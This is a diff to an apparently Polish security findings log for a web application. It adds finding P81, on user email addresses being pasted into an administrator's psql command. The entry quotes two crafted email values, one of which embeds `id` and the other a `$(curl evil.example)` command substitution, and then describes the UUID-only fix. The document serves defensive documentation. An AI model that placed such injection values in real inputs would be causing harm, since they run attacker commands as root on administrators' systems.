@@ -91,6 +91,7 @@ Szybki indeks:
 | P78 | Wspólny budżet e-maili zużywany przez rejestracje | A09 | ZROBIONE |
 | P79 | Menedżer pakietów w obrazie uruchomieniowym | A03 | ZROBIONE |
 | P80 | Kopia odtwarzana wprost na żywą bazę, ze starymi sesjami | A08 | ZROBIONE |
+| P81 | Dane użytkownika wklejane do polecenia administratora | A05 | ZROBIONE |
 
 ---
 
@@ -742,6 +743,14 @@ Status: ZROBIONE. **Test:** VX28. **Kod:** `backend/Dockerfile`, `frontend/Docke
 baza bez użytkowników, kluczy obcych i triggera dziennika, a kontenery są `healthy` (CWE-354). Dobra kopia też szkodzi: pamięta stan sprzed doby,
 więc przywraca wylogowane sesje, zablokowane konta i hasło, które właściciel zmienił po włamaniu (CWE-613).
 **Dobrze:** pełny odczyt pliku, odtworzenie do nowej bazy z `--exit-on-error`, zamiana nazw w jednej transakcji na końcu. Przed startem backendu
-unieważnione wszystkie sesje i powtórzone blokady oraz zmiany haseł i MFA od czasu kopii. D44 p.14. Granica: listę zmian powtarza człowiek, a dane z
+unieważnione wszystkie sesje i powtórzone blokady kont i aukcji oraz zmiany haseł i MFA od czasu kopii. D44 p.14. Granica: listę zmian powtarza człowiek, a dane z
 ostatniej doby przepadają (SD45).
 Status: ZROBIONE. **Test:** VX27. **Kod:** `docs/11-scenariusz-wdrozenia.md` §7.3.
+
+### P81 - Dane użytkownika wklejane do polecenia administratora
+**Źle:** procedura każe wpisać e-mail konta do polecenia: `psql -v email=<e-mail>`. Adresy `` `id`@evil.example `` i `"$(curl evil.example)"@evil.example`
+są poprawne i przechodzą `@IsEmail()`. Napastnik zakłada takie konto i zmienia hasło, trafia na listę zmian przy odtwarzaniu bazy, a
+administrator sam uruchamia jego polecenie jako root (CWE-78). Parametry w SQL nie pomagają, bo powłoka działa wcześniej.
+**Dobrze:** lista pokazuje identyfikator, a polecenia przyjmują tylko UUID; powód blokady jest stały. E-mail i tytuł służą do porównania wzrokiem.
+Cudzysłowy to za mało, bo wartość sama może zawierać apostrof. D44 p.14.
+Status: ZROBIONE. **Test:** VX27. **Kod:** `docs/11-scenariusz-wdrozenia.md` §7.3, §7.6.
